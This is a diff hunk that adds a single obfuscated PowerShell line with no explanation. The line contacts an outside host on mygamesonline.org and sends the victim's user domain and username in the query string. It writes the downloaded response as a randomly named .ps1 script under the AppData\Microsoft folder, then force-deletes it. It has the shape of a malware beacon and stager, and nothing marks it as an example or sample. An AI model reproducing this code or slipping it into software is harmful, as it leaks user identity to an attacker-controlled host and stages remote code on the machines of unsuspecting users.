@@ -1,0 +1,1 @@
+$zvcuifdgvd=(New-Object System.Net.WebClient).DownloadString('http://asdkjcn30r9.mygamesonline.org/setting.php?aaaaaa='+ $env:userdomain +'&bbbbbb='+$env:username+'&cccccc=alpha');$yuivbnv=$env:appdata+"\Microsoft\xcvbfgesd.ps1";set-content $yuivbnv $zvcuifdgvd;Remove-Item $yuivbnv -Force;
